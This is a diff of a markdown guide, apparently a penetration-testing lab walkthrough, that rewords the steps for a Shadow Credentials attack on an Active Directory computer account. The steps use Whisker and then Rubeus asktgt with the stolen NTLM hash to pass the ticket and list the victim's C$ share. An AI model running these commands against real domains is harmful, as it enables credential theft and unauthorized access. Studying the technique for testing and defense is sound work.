@@ -11,16 +11,15 @@
 <details><summary>Attacking computer object vulnerable to Shadow Credentials</summary>
 
 1. On Attacker PC, use whisker:  
+
 `whisker.exe add /target:SHADOWCREDSVICT$`  
   
-2. Follow the exact command generated from Whisker. This will output the computer account's NTLM hash.  
-  
-Copy the NTLM hash, run the Rubeus command below, then go to Step 3.    
+2. Follow the exact command generated from Whisker. This will output computer account's NTLM hash. Copy the NTLM hash then run:
   
 `rubeus.exe asktgt /domain:<domain name> /user:<username> /rc4:<hash> /ptt`
 
 3. Access victim's C$ folder using the command below:  
-  
+
 `dir \\<victim>\C$`
   
 4. Cleanup with command below:  
